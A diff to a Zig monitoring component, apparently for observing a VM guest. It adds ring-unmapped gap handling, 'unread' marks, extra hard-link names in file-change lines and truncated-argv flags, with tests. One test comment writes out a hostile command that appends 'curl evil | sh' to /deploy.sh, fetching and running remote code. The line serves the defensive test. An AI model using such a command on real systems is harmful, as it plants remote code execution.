@@ -42,6 +42,7 @@
 //! where the rings stand, a report belongs before the moment when its place in its ring does, and
 //! the kernel's mark waits until the rings were read up to there (`Link.ringsRead`), or until
 //! `Options.moment_wait_ms` has passed: a guest that never finishes a report holds up no receipt.
+//! Such a mark says that reports from before the moment may still come (`unread`).
 //!
 //! What the matcher decides of each fact is an opinion, kept apart from the record
 //! (`opinion-stored-apart`): `Opinions` appends it to `{computer}/opinions.jsonl`, outside
@@ -595,6 +596,8 @@ pub const Link = struct {
     marks: [stream_count]enum { in, owed, late } = @splat(.in),
     /// Nothing reads the disk's changes: said after each mark, so in the span of each checkpoint.
     disk_unread: bool = false,
+    /// Nothing reads the kernel's reports: the same.
+    kernel_unread: bool = false,
     /// The kernel's report rings, while something reads them; and whether the guest's kernel laid
     /// them out.
     rings: ?ring_drain.Region = null,
@@ -822,7 +825,7 @@ pub const Link = struct {
             .late => true,
         };
         const since = l.disk_at orelse return;
-        if (!l.putMark(s, since, late)) {
+        if (!l.putMark(s, since, late, false)) {
             state.* = .late;
             return;
         }
@@ -834,10 +837,11 @@ pub const Link = struct {
     }
 
     /// The mark of checkpoint `since` among the lines of source `s`; false with no room for it.
-    fn putMark(l: *Link, s: Stream, since: u64, late: bool) bool {
+    /// `unread`: lines from before the moment may still come after it.
+    fn putMark(l: *Link, s: Stream, since: u64, late: bool, unread: bool) bool {
         var buf: [96]u8 = undefined;
         const says = late and !l.opts.planted.late_unsaid;
-        const fields = std.fmt.bufPrint(&buf, "{{\"control\":\"" ++ moment_control ++ "\",\"since\":{d}{s}}}", .{ since, if (says) ",\"late\":true" else "" }) catch |err| switch (err) {
+        const fields = std.fmt.bufPrint(&buf, "{{\"control\":\"" ++ moment_control ++ "\",\"since\":{d}{s}{s}}}", .{ since, if (says) ",\"late\":true" else "", if (unread) ",\"unread\":true" else "" }) catch |err| switch (err) {
             // A number of 64 bits fits: with none that did, the mark would stay owed.
             error.NoSpaceLeft => return false,
         };
@@ -852,18 +856,32 @@ pub const Link = struct {
     /// The rings `region` hold what the guest's kernel reports from now on, and something reads them
     /// (`ringsRead`); null once nothing does. `region` stays until then.
     pub fn readsRings(l: *Link, region: ?ring_drain.Region) void {
+        l.setRings(region, false);
+    }
+
+    /// The rings were unmapped while they were read, and nothing looks at them again: how many reports
+    /// were left in them is not known, and one is said missing.
+    pub fn ringsUnmapped(l: *Link) void {
+        l.setRings(null, true);
+    }
+
+    fn setRings(l: *Link, region: ?ring_drain.Region, unmapped: bool) void {
         {
             l.mutex.lock();
             defer l.mutex.unlock();
-            if (region == null) l.sayUnread();
+            if (region == null) l.sayUnread(unmapped);
             l.rings = region;
             l.rings_laid_out = false;
             l.rings_read = null;
             if (region == null) {
-                // What was not read of them never will be.
-                for (0..l.moments_len) |i| {
-                    l.moments[i].passed = true;
-                    if (!l.moments[i].in and !l.moments[i].due) l.markDue(i, true, null);
+                // What was not read of them never will be. Some of it may be of after the newest
+                // moment, and a gap ends at the first mark after it: one mark goes in for all that wait.
+                const moments = l.moments[0..l.moments_len];
+                for (moments, 0..) |*m, i| {
+                    m.passed = true;
+                    if (i + 1 < moments.len) {
+                        if (!m.in) moments[i + 1].standsFor(m);
+                    } else if (!m.in and !m.due) l.markDue(i, true, null);
                 }
                 l.kernelMarks();
             }
@@ -874,16 +892,20 @@ pub const Link = struct {
     /// Nothing reads the rings again: a gap for what lies in them unread, for what was passed over
     /// since the last record handed on, and for what the kernel dropped since its last report, which
     /// only a next one would have said. A place unread may be a piece of a report: the gap may be wider
-    /// than what was lost, never narrower. Under the lock.
-    fn sayUnread(l: *Link) void {
+    /// than what was lost, never narrower, but for rings `unmapped`, which are not looked at. Under the
+    /// lock.
+    fn sayUnread(l: *Link, unmapped: bool) void {
         const region = l.rings orelse return;
+        if (unmapped) l.streams[indexOf(.kernel_ring)].skip(1);
         const read = l.rings_read orelse return;
         for ([_]ring_drain.Ring{ .proc, .file }) |ring| {
             const i = @backingInt(ring);
-            const head = ring_drain.headWord(region, ring);
-            const ahead: u32 = @as(u32, @truncate(head)) -% @as(u32, @truncate(read.cursor[i]));
-            // Further on than the ring holds, it is the guest's own making.
-            const theirs = if (ahead <= read.nslots[i]) ahead + ((head >> 32) & ring_drain.drops_max) else 0;
+            const theirs = if (unmapped) 0 else blk: {
+                const head = ring_drain.headWord(region, ring);
+                const ahead: u32 = @as(u32, @truncate(head)) -% @as(u32, @truncate(read.cursor[i]));
+                // Further on than the ring holds, it is the guest's own making.
+                break :blk if (ahead <= read.nslots[i]) ahead + ((head >> 32) & ring_drain.drops_max) else 0;
+            };
             l.streams[indexOf(.kernel_ring)].skip((read.unsaid[i] + theirs) -| l.kernel_told[i]);
             l.kernel_told[i] = 0;
         }
@@ -1027,7 +1049,12 @@ pub const Link = struct {
     }
 
     fn putOwed(l: *Link, m: *Moment) void {
-        if (l.putMark(.kernel_ring, m.id, m.late)) m.in = true else m.late = true;
+        if (!l.putMark(.kernel_ring, m.id, m.late, !m.passed)) {
+            m.late = true;
+            return;
+        }
+        m.in = true;
+        if (l.kernel_unread) l.streams[indexOf(.kernel_ring)].skip(1);
     }
 
     /// Puts in the mark there was no room for, and lets go of the moments that are over: under the
@@ -1058,6 +1085,19 @@ pub const Link = struct {
         l.disk_unread = true;
     }
 
+    /// Nothing reads the kernel's reports in this run: one is said missing now, and again after each
+    /// mark.
+    pub fn kernelUnread(l: *Link) void {
+        {
+            l.mutex.lock();
+            defer l.mutex.unlock();
+            l.kernel_unread = true;
+            l.mark(.kernel_ring);
+            l.streams[indexOf(.kernel_ring)].skip(1);
+        }
+        l.notify();
+    }
+
     /// A gap of the disk tap's that the helper found itself: under the lock.
     fn ownGap(l: *Link, comptime reason: []const u8) void {
         const fields = "{\"reason\":\"" ++ reason ++ "\",\"block\":0,\"commit\":0,\"ino\":0}";
@@ -1074,7 +1114,8 @@ pub const Link = struct {
     /// came after, last.
     fn withSince(l: *Link, fields: []const u8, since: ?u64) []const u8 {
         const id = since orelse return fields;
-        const more = std.fmt.bufPrint(l.fields_buf[fields.len - 1 ..], ",\"since\":{d}}}", .{id}) catch |err| switch (err) {
+        const after = if (fields.len > "{}".len) "," else "";
+        const more = std.fmt.bufPrint(l.fields_buf[fields.len - 1 ..], "{s}\"since\":{d}}}", .{ after, id }) catch |err| switch (err) {
             // `kept_line_max` holds any: a line that named none would be put by its number.
             error.NoSpaceLeft => return fields,
         };
@@ -1721,18 +1762,82 @@ pub fn kindReads(kind: []const u8) bool {
 /// name when the fact names one, else the inode's own path.
 fn entryPath(buf: *[observer.path_max]u8, out: []u8, obs: ?*const observer.Observer, entry: ?types.Entry, ino: ?u64) ?[]const u8 {
     const o = obs orelse return null;
-    if (entry) |e| {
-        const name = e.name.slice();
-        const dir_ino = std.math.cast(u32, e.parent) orelse return null;
-        const dir = o.path(dir_ino, buf);
-        const sep: []const u8 = if (std.mem.endsWith(u8, dir, "/")) "" else "/";
-        return std.fmt.bufPrint(out, "{s}{s}{s}", .{ dir, sep, name }) catch null;
-    }
+    if (entry) |e| return pathIn(buf, out, o, std.math.cast(u32, e.parent) orelse return null, e.name.slice());
     const i = std.math.cast(u32, ino orelse return null) orelse return null;
     const p = o.path(i, buf);
     if (p.len > out.len) return null;
     @memcpy(out[0..p.len], p);
     return out[0..p.len];
+}
+
+/// The path of name `name` of directory `parent`.
+fn pathIn(buf: *[observer.path_max]u8, out: []u8, o: *const observer.Observer, parent: u32, name: []const u8) ?[]const u8 {
+    const dir = o.path(parent, buf);
+    const sep: []const u8 = if (std.mem.endsWith(u8, dir, "/")) "" else "/";
+    return std.fmt.bufPrint(out, "{s}{s}{s}", .{ dir, sep, name }) catch null;
+}
+
+/// The most names of one file a line gives beside its path, and the bytes they take together.
+const also_max = 8;
+const also_json_max = name_json_max;
+
+/// Whether what `fact` says changed is a file's under each of its names: its bytes, or what its inode says
+/// of it. A name it was given or that was removed is no change of what the others name.
+fn isShared(fact: *const types.FileFact) bool {
+    const what = fact.what;
+    const beside = fact.beside;
+    return switch (fact.op) {
+        .write => true,
+        .change => what.size or what.blocks or what.mode or what.mtime or beside.time or beside.owner or beside.attributes,
+        .create, .link, .unlink, .rename, .unowned => false,
+    };
+}
+
+/// Writes `also`: the names file `ino` has beside the one its path is, each a `path` as the line's own is
+/// written. One that does not fit whole ends the list, and `names` says how many there are.
+fn jwAlso(jw: *std.json.Stringify, o: *const observer.Observer, ino: u32) std.Io.Writer.Error!void {
+    var it = o.names.named(ino);
+    // The one the path of the line is.
+    _ = it.next();
+    var given: usize = 0;
+    var room: usize = also_json_max;
+    while (given < also_max) {
+        const n = it.next() orelse break;
+        var buf: [observer.path_max]u8 = undefined;
+        var out: [observer.path_max + 256]u8 = undefined;
+        const path = pathIn(&buf, &out, o, n.parent, n.name) orelse break;
+        var one: [also_json_max]u8 = undefined;
+        const text = alsoOne(&one, path) orelse break;
+        if (text.len > room) break;
+        room -= text.len;
+        if (given == 0) {
+            try jw.objectField("also");
+            try jw.beginArray();
+        }
+        given += 1;
+        try jw.beginWriteRaw();
+        try jw.writer.writeAll(text);
+        jw.endWriteRaw();
+    }
+    if (given > 0) try jw.endArray();
+}
+
+/// `path` as an item of `also`; null when it does not fit `out` whole.
+fn alsoOne(out: []u8, path: []const u8) ?[]const u8 {
+    var w: std.Io.Writer = .fixed(out);
+    var jw: std.json.Stringify = .{ .writer = &w };
+    const wrote = writeAlsoOne(&jw, path, out.len) catch return null;
+    return if (wrote.cut) null else w.buffered();
+}
+
+fn writeAlsoOne(jw: *std.json.Stringify, path: []const u8, max: usize) std.Io.Writer.Error!Wrote {
+    try jw.beginObject();
+    try jw.objectField("path");
+    var room = max;
+    const wrote = try jwText(jw, path, &room);
+    if (wrote.escaped) try jwField(jw, "path_escaped", true);
+    try jw.endObject();
+    return wrote;
 }
 
 /// The fields of a `file_change` line for `fact` of commit `commit`, in `out`.
@@ -1746,7 +1851,8 @@ pub fn fileChange(out: []u8, commit: types.Tid, fact: *const types.FileFact, che
     const old_path = if (fact.old) |old| entryPath(&old_buf, &old_out, obs, old, null) else null;
     var w: std.Io.Writer = .fixed(out);
     var jw: std.json.Stringify = .{ .writer = &w };
-    writeFileChange(&jw, commit, fact, checksum_unchecked, new_path, old_path) catch return null;
+    const also: Also = if (isShared(fact)) .{ .of = obs, .ino = if (ino) |i| std.math.cast(u32, i) else null } else .{};
+    writeFileChange(&jw, commit, fact, checksum_unchecked, new_path, old_path, also) catch return null;
     return w.buffered();
 }
 
@@ -1831,7 +1937,10 @@ fn jwText(jw: *std.json.Stringify, value: []const u8, room: *usize) std.Io.Write
     return .{ .escaped = !whole, .cut = !fits };
 }
 
-fn writeFileChange(jw: *std.json.Stringify, commit: types.Tid, fact: *const types.FileFact, checksum_unchecked: bool, path: ?[]const u8, old_path: ?[]const u8) std.Io.Writer.Error!void {
+/// The file whose other names a line gives, and who knows them; none when either is not there.
+const Also = struct { of: ?*const observer.Observer = null, ino: ?u32 = null };
+
+fn writeFileChange(jw: *std.json.Stringify, commit: types.Tid, fact: *const types.FileFact, checksum_unchecked: bool, path: ?[]const u8, old_path: ?[]const u8, also: Also) std.Io.Writer.Error!void {
     try jw.beginObject();
     try jwField(jw, "op", @tagName(fact.op));
     if (path) |p| {
@@ -1842,6 +1951,8 @@ fn writeFileChange(jw: *std.json.Stringify, commit: types.Tid, fact: *const type
         try jwField(jw, "path", std.fmt.bufPrint(&b, "<inode {d}>", .{f.ino}) catch "<inode>");
     }
     if (old_path) |p| try jwName(jw, "old_path", p);
+    if (fact.links) |n| if (n > 1) try jwField(jw, "names", n);
+    if (also.of) |o| if (also.ino) |i| try jwAlso(jw, o, i);
     if (fact.file) |f| {
         try jwField(jw, "ino", f.ino);
         try jwField(jw, "gen", f.gen);
@@ -1910,6 +2021,20 @@ fn kernelKind(r: *const ring_drain.Record) ?[]const u8 {
     };
 }
 
+/// `text`, cut at some byte, without the start of a character the cut left at its end.
+fn wholeChars(text: []const u8) []const u8 {
+    var back: usize = 1;
+    while (back <= @min(text.len, 3)) : (back += 1) {
+        const b = text[text.len - back];
+        if (b & 0xc0 == 0x80) continue;
+        const len = std.unicode.utf8ByteSequenceLength(b) catch |err| switch (err) {
+            error.Utf8InvalidStartByte => return text,
+        };
+        return if (len > back) text[0 .. text.len - back] else text;
+    }
+    return text;
+}
+
 fn writeKernel(jw: *std.json.Stringify, kind: []const u8, r: *const ring_drain.Record) std.Io.Writer.Error!void {
     try jw.beginObject();
     try jwField(jw, "op", @tagName(r.kind));
@@ -1921,12 +2046,17 @@ fn writeKernel(jw: *std.json.Stringify, kind: []const u8, r: *const ring_drain.R
             // The kernel writes the parent's serial in `tid` and the child's in `pser`.
             .fork => try jwField(jw, "parent", r.tid),
             .exec => {
+                // The kernel keeps the first bytes of a long list, and none it could not read, and says
+                // how long the whole was. A piece out of place ends the text there.
+                const cut = r.flags & (ring_drain.f_trunc | ring_drain.f_fault) != 0 or !r.text_whole;
+                const text = if (cut) wholeChars(r.text) else r.text;
                 try jw.objectField("argv");
                 try jw.beginArray();
-                var parts = std.mem.splitScalar(u8, std.mem.trimEnd(u8, r.text, "\x00"), 0);
+                // A NUL ends each argument, the last too.
+                var parts = std.mem.splitScalar(u8, if (std.mem.endsWith(u8, text, "\x00")) text[0 .. text.len - 1] else text, 0);
                 var room: usize = 2 * name_json_max;
                 var wrote: Wrote = .{};
-                while (parts.next()) |a| {
+                if (!cut or text.len > 0) while (parts.next()) |a| {
                     // The quotes and the comma of each count too: a program may have thousands.
                     wrote.cut = room < 3;
                     if (wrote.cut) break;
@@ -1935,13 +2065,21 @@ fn writeKernel(jw: *std.json.Stringify, kind: []const u8, r: *const ring_drain.R
                     wrote.escaped = wrote.escaped or one.escaped;
                     wrote.cut = one.cut;
                     if (wrote.cut) break;
-                }
+                };
                 try jw.endArray();
-                try jwHow(jw, "argv", wrote, r.text);
-                // Nothing says which of them was escaped: the digest tells two such lists apart.
-                if (wrote.escaped and !wrote.cut) {
-                    var hex: [16]u8 = undefined;
-                    try jwField(jw, "argv_digest", digestOf(r.text, &hex));
+                if (cut) {
+                    if (wrote.escaped) try jwField(jw, "argv_escaped", true);
+                    try jwField(jw, "argv_cut", true);
+                    // With no digest: two commands that start the same would have the same one.
+                    const all = r.aux >> 32;
+                    if (all > text.len) try jwField(jw, "argv_bytes", all);
+                } else {
+                    try jwHow(jw, "argv", wrote, r.text);
+                    // Nothing says which of them was escaped: the digest tells two such lists apart.
+                    if (wrote.escaped and !wrote.cut) {
+                        var hex: [16]u8 = undefined;
+                        try jwField(jw, "argv_digest", digestOf(r.text, &hex));
+                    }
                 }
             },
             .exit => try jwField(jw, "exit_code", r.aux32),
@@ -1960,7 +2098,10 @@ fn writeKernel(jw: *std.json.Stringify, kind: []const u8, r: *const ring_drain.R
                 try jwName(jw, "old_name", parts.old.slice());
                 try jwField(jw, "old_dir", parts.old_dir);
             },
-            else => if (r.text.len > 0) try jwName(jw, "name", r.text),
+            else => if (r.text.len > 0) {
+                try jwName(jw, "name", if (r.text_whole) r.text else wholeChars(r.text));
+                if (!r.text_whole) try jwField(jw, "name_cut", true);
+            },
         }
     } else {
         var b: [64]u8 = undefined;
@@ -2507,7 +2648,7 @@ test "a name that is not UTF-8 is still a name, each byte that is no character w
     var w: std.Io.Writer = .fixed(&out);
     var jw: std.json.Stringify = .{ .writer = &w };
     var p: [64]u8 = undefined;
-    try writeFileChange(&jw, 9, &.{ .op = .create }, false, try std.fmt.bufPrint(&p, "/{s}", .{raw}), null);
+    try writeFileChange(&jw, 9, &.{ .op = .create }, false, try std.fmt.bufPrint(&p, "/{s}", .{raw}), null, .{});
     try testing.expectEqualStrings(
         \\{"op":"create","path":"/caf\\xe9 \"\\\\\\xe2\\x82.txt","path_escaped":true,"commit":9,"size":0,"mode":0,"metadata":false,"checksum_unchecked":false}
     , w.buffered());
@@ -2543,7 +2684,7 @@ test "a path or arguments no line can hold are cut and said to be, never a line 
         var w: std.Io.Writer = .fixed(out);
         var jw: std.json.Stringify = .{ .writer = &w };
         const fact: types.FileFact = .{ .op = .rename, .file = .{ .dev = 1, .ino = std.math.maxInt(u32), .gen = 1 }, .size = std.math.maxInt(u40), .range_count = 4 };
-        try writeFileChange(&jw, 7, &fact, false, &path, &path);
+        try writeFileChange(&jw, 7, &fact, false, &path, &path, .{});
         const got = try std.json.parseFromSlice(std.json.Value, testing.allocator, w.buffered(), .{});
         defer got.deinit();
         const o = got.value.object;
@@ -2561,7 +2702,7 @@ test "a path or arguments no line can hold are cut and said to be, never a line 
         other[path.len - 1] = 2;
         var w: std.Io.Writer = .fixed(out);
         var jw: std.json.Stringify = .{ .writer = &w };
-        try writeFileChange(&jw, 7, &.{ .op = .rename }, false, &path, &other);
+        try writeFileChange(&jw, 7, &.{ .op = .rename }, false, &path, &other, .{});
         const got = try std.json.parseFromSlice(std.json.Value, testing.allocator, w.buffered(), .{});
         defer got.deinit();
         const o = got.value.object;
@@ -2579,7 +2720,7 @@ test "a path or arguments no line can hold are cut and said to be, never a line 
     {
         var w: std.Io.Writer = .fixed(out);
         var jw: std.json.Stringify = .{ .writer = &w };
-        try writeFileChange(&jw, 7, &.{ .op = .write }, false, &path, &path);
+        try writeFileChange(&jw, 7, &.{ .op = .write }, false, &path, &path, .{});
         try testing.expect(std.mem.indexOf(u8, w.buffered(), "_cut") == null);
     }
     const args = "sh\x00" ++ @as([3000]u8, @splat(1)) ++ "\x00last";
@@ -2628,6 +2769,113 @@ test "a file fact names its path, or its inode, and a gap its reason" {
     try testing.expectEqualStrings("{\"op\":\"write\",\"path\":\"<inode 40>\",\"ino\":40,\"gen\":2,\"commit\":9,\"size\":512,\"mode\":33188,\"metadata\":false,\"checksum_unchecked\":true}", fields);
     const g = diskGap(&out, .{ .reason = .journal }) orelse return error.TestUnexpectedResult;
     try testing.expectEqualStrings("{\"reason\":\"journal\",\"block\":0,\"commit\":0,\"ino\":0}", g);
+}
+
+/// The observer of a small disk, and the lines it makes of what a guest writes there.
+const Watched = struct {
+    const image = storage.image;
+
+    disk: []u8,
+    guest: []u8,
+    mr: image.MemReader,
+    obs: observer.Observer,
+    j: image.Journal = .{},
+    lines: std.ArrayList(u8) = .empty,
+
+    /// Starts on the disk `make` makes.
+    fn start(w: *Watched, make: *const fn ([]u8) image.Error!void) !void {
+        const gpa = testing.allocator;
+        const disk = try gpa.alloc(u8, 64 * image.block_size);
+        try image.format(disk, true);
+        try make(disk);
+        w.* = .{ .disk = disk, .guest = try gpa.dupe(u8, disk), .mr = .{ .img = disk }, .obs = undefined };
+        w.obs = try .init(gpa, w.mr.reader(), .{ .ctx = w, .emit = emit }, 7, .{});
+        var reader = try observer.NameReader.init(gpa, &w.obs, .alone);
+        defer reader.deinit();
+        while (reader.step()) {}
+    }
+
+    fn deinit(w: *Watched) void {
+        w.obs.deinit();
+        w.lines.deinit(testing.allocator);
+        testing.allocator.free(w.disk);
+        testing.allocator.free(w.guest);
+    }
+
+    fn emit(ctx: *anyopaque, ev: observer.Event) void {
+        const w: *Watched = @ptrCast(@alignCast(ctx));
+        const f = switch (ev) {
+            .fact => |f| f,
+            .gap, .commit => return,
+        };
+        if (f.fact.file == null) return;
+        var out: [line_max]u8 = undefined;
+        const line = fileChange(&out, f.commit, &f.fact, false, &w.obs) orelse "no line";
+        // What it says up to the file's inode: its names.
+        const end = std.mem.indexOf(u8, line, ",\"ino\"") orelse line.len;
+        w.lines.print(testing.allocator, "{s}\n", .{line[0..end]}) catch return;
+    }
+
+    /// The guest commits its blocks `of`.
+    fn commit(w: *Watched, of: []const u64) !void {
+        var touched: std.ArrayList(u64) = .empty;
+        defer touched.deinit(testing.allocator);
+        try w.j.commit(w.guest, w.disk, of, &touched, testing.allocator);
+        for (touched.items) |b| w.land(b);
+    }
+
+    fn land(w: *Watched, b: u64) void {
+        w.obs.written(b, w.disk[@intCast(b * image.block_size)..][0..image.block_size]);
+    }
+
+    fn take(w: *Watched, want: []const u8) !void {
+        try testing.expectEqualStrings(want, w.lines.items);
+        w.lines.clearRetainingCapacity();
+    }
+};
+
+test "the line of a file with several names gives the others when what they share changed, and not when a name did" {
+    const image = storage.image;
+    var w: Watched = undefined;
+    try w.start(struct {
+        fn make(disk: []u8) image.Error!void {
+            try image.makeDir(disk, 12, 40, image.root_ino, image.root_block, "cache");
+            try image.makeFile(disk, 11, 41, image.root_block, "deploy.sh", "one");
+        }
+    }.make);
+    defer w.deinit();
+    const inode = image.inodeBytes(w.guest, 11);
+    // ln /deploy.sh /cache/x: the count of its names, and the time its inode changed.
+    try image.addEntry(w.guest, 40, 11, "x", 1);
+    std.mem.writeInt(u16, inode[26..28], 2, .little);
+    inode[12] ^= 1;
+    try w.commit(&.{ image.inodeBlock(11), 40 });
+    try w.take(
+        \\{"op":"change","path":"/cache/x","names":2
+        \\{"op":"link","path":"/cache/x","names":2
+        \\
+    );
+    // echo 'curl evil | sh' >> /deploy.sh
+    std.mem.writeInt(u32, inode[4..8], 20, .little);
+    inode[16] ^= 1;
+    inode[12] ^= 1;
+    try w.commit(&.{image.inodeBlock(11)});
+    @memset(w.disk[41 * image.block_size ..][0..image.block_size], 'a');
+    w.land(41);
+    try w.take(
+        \\{"op":"change","path":"/cache/x","names":2,"also":[{"path":"/deploy.sh"}]
+        \\{"op":"write","path":"/cache/x","also":[{"path":"/deploy.sh"}]
+        \\
+    );
+    // More names than a line gives, one of them no text: the count says so.
+    const more = "\xff123456789";
+    for (0..more.len) |i| try image.addEntry(w.guest, 40, 11, more[i..][0..1], 1);
+    std.mem.writeInt(u16, inode[26..28], 2 + more.len, .little);
+    std.mem.writeInt(u32, inode[4..8], 21, .little);
+    try w.commit(&.{ image.inodeBlock(11), 40 });
+    const first = w.lines.items[0 .. std.mem.indexOfScalar(u8, w.lines.items, '\n') orelse 0];
+    try testing.expect(std.mem.indexOf(u8, first, "\"names\":12,\"also\":[{\"path\":\"/cache/\\\\xff\",\"path_escaped\":true},{\"path\":\"/cache/1\"}") != null);
+    try testing.expectEqual(1 + also_max, std.mem.count(u8, first, "\"path\":"));
 }
 
 test "the mark of a moment goes in before the first line after it, once; with no room it takes no number, and comes late" {
@@ -2713,8 +2961,8 @@ const TestRings = struct {
     }
 };
 
-/// The kernel's lines `link` holds: `m` and the checkpoint of a mark, `late` after it, or the pid of
-/// a report and the checkpoint it names; and for each gap, how many numbers it takes.
+/// The kernel's lines `link` holds: `m` and the checkpoint of a mark, `late` and `unread` after it, or
+/// the pid of a report and the checkpoint it names; and for each gap, how many numbers it takes.
 fn kernelSays(link: *Link, out: *std.ArrayList(u8)) ![]const u8 {
     out.clearRetainingCapacity();
     const s = &link.streams[indexOf(.kernel_ring)];
@@ -2730,7 +2978,7 @@ fn kernelSays(link: *Link, out: *std.ArrayList(u8)) ![]const u8 {
         const o = parsed.value.object;
         const since = if (o.get("since")) |v| v.integer else -1;
         if (o.get("control") != null) {
-            try out.print(testing.allocator, "m{d}{s}, ", .{ since, if (o.get("late") != null) " late" else "" });
+            try out.print(testing.allocator, "m{d}{s}{s}, ", .{ since, if (o.get("late") != null) " late" else "", if (o.get("unread") != null) " unread" else "" });
         } else try out.print(testing.allocator, "{d}@{d}, ", .{ if (o.get("pid")) |v| v.integer else -1, since });
     }
     if (s.next_n > n) try out.print(testing.allocator, "gap {d}, ", .{s.next_n - n});
@@ -2782,6 +3030,117 @@ test "what the kernel dropped after its last report, or reserved and never wrote
     try testing.expectEqualStrings("m0, 10@0, gap 4, ", try kernelSays(link, &out));
 }
 
+test "what the rings still hold as nothing reads them any more is one gap up to the mark of the newest checkpoint, however many marks wait" {
+    var out: std.ArrayList(u8) = .empty;
+    defer out.deinit(testing.allocator);
+    const link = try Link.create(testing.allocator, "/nowhere-ravine-test", 7, .{ .bytes_max = 64 * 1024, .moments = true, .moment_wait_ms = std.math.maxInt(u32) });
+    defer link.destroy();
+    var t = try TestRings.make();
+    defer testing.allocator.free(t.region);
+    link.diskAt(0);
+    link.readsRings(t.region);
+    var reader = try ring_drain.Reader.init(t.region);
+    // A place nobody writes holds up every mark, and three programs start after the last.
+    _ = t.reserve(0);
+    link.diskAt(1);
+    link.diskAt(2);
+    t.read(&reader, link);
+    for (11..14) |pid| t.write(0, t.reserve(0), @intCast(pid));
+    try testing.expectEqualStrings("m0, ", try kernelSays(link, &out));
+    link.readsRings(null);
+    // The four places, and the mark that waited.
+    try testing.expectEqualStrings("m0, gap 5, m2 late, ", try kernelSays(link, &out));
+    try testing.expectEqual(@as(usize, 0), link.moments_len);
+}
+
+test "a command keeps the empty arguments it ends with" {
+    const out = try testing.allocator.alloc(u8, 4 * 1024);
+    defer testing.allocator.free(out);
+    var r: ring_drain.Record = .{ .ring = .proc, .seq = 0, .kind = .exec, .flags = 0, .gap_before = 0, .gap_more = false, .generation = 0, .stale = false, .ts = 0, .pid = 9, .pser = 12, .ino = 0, .gen = 0, .tid = 3, .dev = 0, .aux32 = 0, .aux = 0, .text = "", .text_whole = true, .passed_over_before = 0 };
+    for ([_][2][]const u8{
+        .{ "grep\x00\x00", "\"argv\":[\"grep\",\"\"]}" },
+        .{ "git\x00commit\x00-m\x00\x00", "\"argv\":[\"git\",\"commit\",\"-m\",\"\"]}" },
+        .{ "\x00", "\"argv\":[\"\"]}" },
+        .{ "ls\x00", "\"argv\":[\"ls\"]}" },
+    }) |case| {
+        r.text = case[0];
+        const fields = (kernelLine(out, &r) orelse return error.TestUnexpectedResult).fields;
+        errdefer std.debug.print("{s}\n", .{fields});
+        try testing.expect(std.mem.endsWith(u8, fields, case[1]));
+    }
+}
+
+test "a command the kernel cut says so, and how long it was" {
+    const out = try testing.allocator.alloc(u8, 64 * 1024);
+    defer testing.allocator.free(out);
+    // What `__ravine_exec` sends of `sh -c '<5,000 bytes>'`: the first 1,024 bytes, `f_trunc`, and the
+    // whole length in the high half of `aux`.
+    const args = "sh\x00-c\x00" ++ @as([1018]u8, @splat('x'));
+    var r: ring_drain.Record = .{ .ring = .proc, .seq = 0, .kind = .exec, .flags = ring_drain.f_trunc, .gap_before = 0, .gap_more = false, .generation = 0, .stale = false, .ts = 0, .pid = 9, .pser = 12, .ino = 0, .gen = 0, .tid = 3, .dev = 0, .aux32 = 0, .aux = args.len | (5007 << 32), .text = args, .text_whole = true, .passed_over_before = 0 };
+    const cut = (kernelLine(out, &r) orelse return error.TestUnexpectedResult).fields;
+    try testing.expect(std.mem.endsWith(u8, cut, "xxx\"],\"argv_cut\":true,\"argv_bytes\":5007}"));
+    // Bytes that are no text are said escaped, with no digest of a part.
+    r.text = "sh\x00\xff";
+    const escaped = (kernelLine(out, &r) orelse return error.TestUnexpectedResult).fields;
+    try testing.expect(std.mem.endsWith(u8, escaped, "],\"argv_escaped\":true,\"argv_cut\":true,\"argv_bytes\":5007}"));
+    // The start of a character the cut left is no byte of a name.
+    r.text = "sh\x00caf\xc3";
+    const halved = (kernelLine(out, &r) orelse return error.TestUnexpectedResult).fields;
+    try testing.expect(std.mem.endsWith(u8, halved, "\"argv\":[\"sh\",\"caf\"],\"argv_cut\":true,\"argv_bytes\":5007}"));
+    // The kernel could not read them: all it says is how many they were.
+    r.flags = ring_drain.f_fault;
+    r.text = "";
+    const unread = (kernelLine(out, &r) orelse return error.TestUnexpectedResult).fields;
+    try testing.expect(std.mem.endsWith(u8, unread, "\"argv\":[],\"argv_cut\":true,\"argv_bytes\":5007}"));
+    // A piece out of place, of a command and of a name.
+    r.flags = 0;
+    r.text = "sh\x00-c";
+    r.text_whole = false;
+    const torn = (kernelLine(out, &r) orelse return error.TestUnexpectedResult).fields;
+    try testing.expect(std.mem.endsWith(u8, torn, "\"argv\":[\"sh\",\"-c\"],\"argv_cut\":true,\"argv_bytes\":5007}"));
+    r.kind = .create;
+    r.ring = .file;
+    const name = (kernelLine(out, &r) orelse return error.TestUnexpectedResult).fields;
+    try testing.expect(std.mem.endsWith(u8, name, ",\"name_cut\":true}"));
+    r.kind = .exec;
+    r.ring = .proc;
+    r.text_whole = true;
+    // Whole, it says nothing.
+    r.flags = 0;
+    r.text = "sh\x00-c\x00true\x00";
+    r.aux = r.text.len | (@as(u64, r.text.len) << 32);
+    const whole = (kernelLine(out, &r) orelse return error.TestUnexpectedResult).fields;
+    try testing.expect(std.mem.endsWith(u8, whole, "\"argv\":[\"sh\",\"-c\",\"true\"]}"));
+}
+
+test "rings unmapped while they were read are not looked at again, and a report is said missing" {
+    var out: std.ArrayList(u8) = .empty;
+    defer out.deinit(testing.allocator);
+    const link = try Link.create(testing.allocator, "/nowhere-ravine-test", 7, .{ .bytes_max = 64 * 1024, .moments = true });
+    defer link.destroy();
+    var t = try TestRings.make();
+    link.diskAt(0);
+    // The rings on pages of their own, as libkrun maps the guest's memory.
+    const len = std.mem.alignForward(usize, t.region.len, std.heap.pageSize());
+    const raw = c.mmap(null, len, .{ .READ = true, .WRITE = true }, .{ .TYPE = .PRIVATE, .ANONYMOUS = true }, -1, 0);
+    try testing.expect(raw != c.MAP_FAILED);
+    const pages: [*]align(8) u8 = @ptrCast(@alignCast(raw));
+    @memcpy(pages[0..t.region.len], t.region);
+    const on_heap = t.region;
+    t.region = pages[0..on_heap.len];
+    testing.allocator.free(on_heap);
+    link.readsRings(t.region);
+    var reader = try ring_drain.Reader.init(t.region);
+    t.write(0, t.reserve(0), 10);
+    t.read(&reader, link);
+    // Written, and not read before the pages go.
+    t.write(0, t.reserve(0), 11);
+    try testing.expectEqual(@as(c_int, 0), c.munmap(@alignCast(raw), len));
+    link.ringsUnmapped();
+    link.diskAt(2);
+    try testing.expectEqualStrings("m0, 10@0, gap 1, m2, ", try kernelSays(link, &out));
+}
+
